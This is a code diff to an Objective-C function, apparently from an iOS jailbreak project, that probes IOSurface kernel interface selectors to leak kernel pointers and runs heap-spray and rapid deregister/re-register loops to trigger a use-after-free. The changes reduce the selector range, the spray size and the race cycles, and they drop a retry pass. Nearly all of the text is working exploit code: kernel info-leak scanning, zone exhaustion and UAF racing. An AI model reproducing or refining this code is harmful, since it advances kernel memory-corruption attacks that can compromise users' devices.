@@ -48663,20 +48663,19 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
 
         if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; sym_sc(conn); if (sym_cfr) sym_cfr(surfRef); done(results); return; }
 
-        // KK2: Selector output scan — try selectors 0-16, 19-25 with output buffers
-        log(@"JB73: --- KK2: Selector output scan ---");
+        // KK2: Selector output scan — SAFE selectors only (9-16, 19-25)
+        // sel0-8 are CRUD ops that crash with wrong inputs
+        log(@"JB73: --- KK2: Safe selector output scan (9-16,19-25) ---");
         int kk2_kptrs = 0;
         uint64_t kk2_leaked = 0;
         {
-            // Skip sel17 (async only) and sel18 (deregister)
-            int selsToTry[] = {0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 19, 20, 21, 22, 23, 24, 25};
-            int numSels = 24;
+            int selsToTry[] = {9, 10, 11, 12, 13, 14, 15, 16, 19, 20, 21, 22, 23, 24, 25};
+            int numSels = 15;
 
             for (int si = 0; si < numSels; si++) {
                 if (isr_stopped()) break;
                 int sel = selsToTry[si];
 
-                // Try with surfID as input, output struct buffer
                 uint64_t scalarIn[3] = {surfID, 0, 0};
                 uint64_t scalarOut[16];
                 memset(scalarOut, 0, sizeof(scalarOut));
@@ -48688,11 +48687,9 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                 int kr = sym_call(conn, sel, scalarIn, 1, NULL, 0,
                                   scalarOut, &scalarOutCnt, structOut, &structOutSz);
 
-                // Check if we got output data
                 int gotScalar = 0;
                 int gotStruct = 0;
                 if (kr == 0 || kr == (int)0xE00002C2) {
-                    // Check scalar output
                     for (uint32_t j = 0; j < scalarOutCnt && j < 16; j++) {
                         if (scalarOut[j] != 0) gotScalar = 1;
                         if ((scalarOut[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
@@ -48709,7 +48706,6 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                         }
                     }
 
-                    // Check struct output
                     if (structOutSz > 0 && structOutSz <= 256) {
                         for (size_t off = 0; off + 8 <= structOutSz; off += 4) {
                             uint64_t qw = 0;
@@ -48725,38 +48721,16 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                     }
                 }
 
-                if (gotScalar || gotStruct || kr == 0) {
-                    log([NSString stringWithFormat:@"JB73: KK2 sel=%d kr=0x%x scalarCnt=%u structSz=%zu scalar0=0x%llx",
-                         sel, (unsigned)kr, scalarOutCnt, structOutSz, scalarOut[0]]);
-                    if (gotStruct) {
-                        NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK2 sel=%d struct: ", sel];
-                        int dl = (int)structOutSz < 64 ? (int)structOutSz : 64;
-                        for (int i = 0; i < dl; i++) {
-                            [hex appendFormat:@"%02x", structOut[i]];
-                            if ((i & 3) == 3) [hex appendString:@" "];
-                        }
-                        log(hex);
+                log([NSString stringWithFormat:@"JB73: KK2 sel=%d kr=0x%x sCnt=%u stSz=%zu s0=0x%llx",
+                     sel, (unsigned)kr, scalarOutCnt, structOutSz, scalarOut[0]]);
+                if (gotStruct) {
+                    NSMutableString *hex = [NSMutableString stringWithFormat:@"JB73: KK2 sel=%d struct: ", sel];
+                    int dl = (int)structOutSz < 64 ? (int)structOutSz : 64;
+                    for (int i = 0; i < dl; i++) {
+                        [hex appendFormat:@"%02x", structOut[i]];
+                        if ((i & 3) == 3) [hex appendString:@" "];
                     }
-                }
-
-                // Also try with 3 scalar inputs
-                memset(scalarOut, 0, sizeof(scalarOut));
-                scalarOutCnt = 16;
-                memset(structOut, 0, 256);
-                structOutSz = 256;
-                int kr2 = sym_call(conn, sel, scalarIn, 3, NULL, 0,
-                                   scalarOut, &scalarOutCnt, structOut, &structOutSz);
-                if (kr2 == 0 && kr2 != kr) {
-                    log([NSString stringWithFormat:@"JB73: KK2 sel=%d (3in) kr=0x%x scalarCnt=%u structSz=%zu s0=0x%llx",
-                         sel, (unsigned)kr2, scalarOutCnt, structOutSz, scalarOut[0]]);
-                    for (uint32_t j = 0; j < scalarOutCnt && j < 16; j++) {
-                        if ((scalarOut[j] & 0xFFFFFF0000000000ULL) == 0xFFFFFE0000000000ULL) {
-                            kk2_kptrs++;
-                            if (!kk2_leaked) kk2_leaked = scalarOut[j];
-                            log([NSString stringWithFormat:@"JB73: !! KK2 SCALAR_KPTR(3) sel=%d idx=%u val=0x%llx",
-                                 sel, j, scalarOut[j]]);
-                        }
-                    }
+                    log(hex);
                 }
             }
 
@@ -48775,9 +48749,9 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
             unsigned int wp = 0;
             mach_port_allocate(mach_task_self(), 1, &wp);
 
-            // Pre-exhaust zone
+            // Pre-exhaust zone with 128 properties (reduced from 512)
             if (sym_setval && surfRef) {
-                for (int i = 0; i < 512; i++) {
+                for (int i = 0; i < 128; i++) {
                     NSString *key = [NSString stringWithFormat:@"race_%03d", i];
                     uint8_t val[32];
                     memset(val, 0xAA, 32);
@@ -48786,8 +48760,8 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
                 }
             }
 
-            // 100 rapid UAF cycles — no delay between deregister and re-register
-            for (int cycle = 0; cycle < 100; cycle++) {
+            // 15 rapid UAF cycles
+            for (int cycle = 0; cycle < 15; cycle++) {
                 if (isr_stopped()) break;
 
                 uint64_t regIn[3] = {surfID, 0xCC73000000000000ULL | (uint64_t)cycle, 0};
@@ -48854,7 +48828,7 @@ void iosurface_notify_trigger_leak(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
 
             // Cleanup
             if (sym_remval && surfRef) {
-                for (int i = 0; i < 512; i++) {
+                for (int i = 0; i < 128; i++) {
                     NSString *key = [NSString stringWithFormat:@"race_%03d", i];
                     sym_remval(surfRef, (__bridge void *)key);
                 }
